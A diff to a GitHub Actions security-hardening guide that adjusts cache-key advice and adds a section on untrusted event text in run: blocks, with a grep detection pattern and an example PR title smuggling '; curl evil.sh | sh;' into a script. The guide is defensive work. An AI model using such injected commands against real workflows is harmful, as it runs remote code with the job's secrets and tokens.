@@ -116,10 +116,12 @@ on: pull_request_target
 
 **Why:** Cache scope is the whole repo. A low-entropy key (`key: deps-${{ runner.os }}`) lets one workflow run pollute the cache that another, privileged workflow restores. This is the bridge the TanStack attack used between the fork PR and the release workflow.
 
-**Fix:** Add `github.sha` or `hashFiles('**/lockfile')` to the cache key.
+**Fix:** Derive the key from the lockfile. Leave `github.sha` out of a dependency cache: a key that changes on every commit never hits exactly (`ci-audit` grades hit rate).
 ```yaml
-key: deps-${{ runner.os }}-${{ hashFiles('pnpm-lock.yaml') }}-${{ github.sha }}
+key: deps-${{ runner.os }}-${{ hashFiles('pnpm-lock.yaml') }}
 ```
+
+A lockfile hash is predictable, so it does not stop a deliberate poisoning. The control for that is a privileged job that restores no cache at all (`release-checklist.md` item 9).
 
 ## 6. OIDC (`id-token: write`)
 
@@ -172,7 +174,7 @@ grep -hE 'uses: [^@]+@' .github/workflows/*.yml \
 docker run --rm -t -v "$(pwd):/repo:ro" ghcr.io/zizmorcore/zizmor:latest /repo/.github/workflows
 ```
 
-Then add a workflow that keeps it enforced. `repo-hardening` Step 3 applies this file:
+Then add a workflow that keeps it enforced. `repo-hardening` Step 6 applies this file:
 
 ```yaml
 name: Lint CI workflows
@@ -220,3 +222,26 @@ For each branch returned, read its workflow files and apply items 1–8. A branc
 **Why:** hardening the default branch does not retire the old workflow files. Several triggers can still reach a non-default ref — `workflow_dispatch` with a branch selector, `push:` filters that match the stale branch, and a `schedule:` in a workflow file that exists only there. The Nx compromise ran through a workflow version that had already been fixed on the default branch. Long-lived forks and abandoned release branches are the usual carriers.
 
 **Fix:** delete the branch if it is merged or abandoned (`git push origin --delete <branch>`). If it must stay, forward-port the workflow fix to it. A branch ruleset restricting `creation` does not help here — the branch already exists.
+
+## 11. Untrusted Event Text in `run:`
+
+**Detection:** a `${{ }}` expression holding text an outsider writes, inside a `run:` block or an `actions/github-script` `script:`.
+
+```bash
+grep -nE '\$\{\{[^}]*github\.(head_ref|event\.[]a-z0-9_.*[]*(title|body|message|name|email|label|ref|head_branch|page_name))' .github/workflows/*.y*ml
+```
+
+The usual carriers are issue and PR titles and bodies, comment and review bodies, commit messages and author fields, and branch names (`github.head_ref`, `github.event.pull_request.head.ref`, `github.event.workflow_run.head_branch`). Numbers, ids, and SHAs are not findings. Neither is the same expression under `env:`, `if:`, or a `with:` input the action treats as data; `script:` is a `with:` input that is executed, so it is a finding.
+
+**Severity:** critical when the trigger gives an outsider's event secrets or a write token (`issues`, `issue_comment`, `discussion`, `pull_request_target`, `workflow_run`). High otherwise.
+
+**Why:** the expression is pasted into the script before the shell starts, so a PR titled `"; curl evil.sh | sh; "` runs as a command with everything the job holds. Quoting inside the script does not help, because the text can close the quote.
+
+**Fix:** pass the value through the environment, where the shell reads it as data:
+```yaml
+- env:
+    TITLE: ${{ github.event.pull_request.title }}
+  run: echo "$TITLE"
+```
+
+In `actions/github-script`, read `context.payload` or `process.env` instead of an expression.
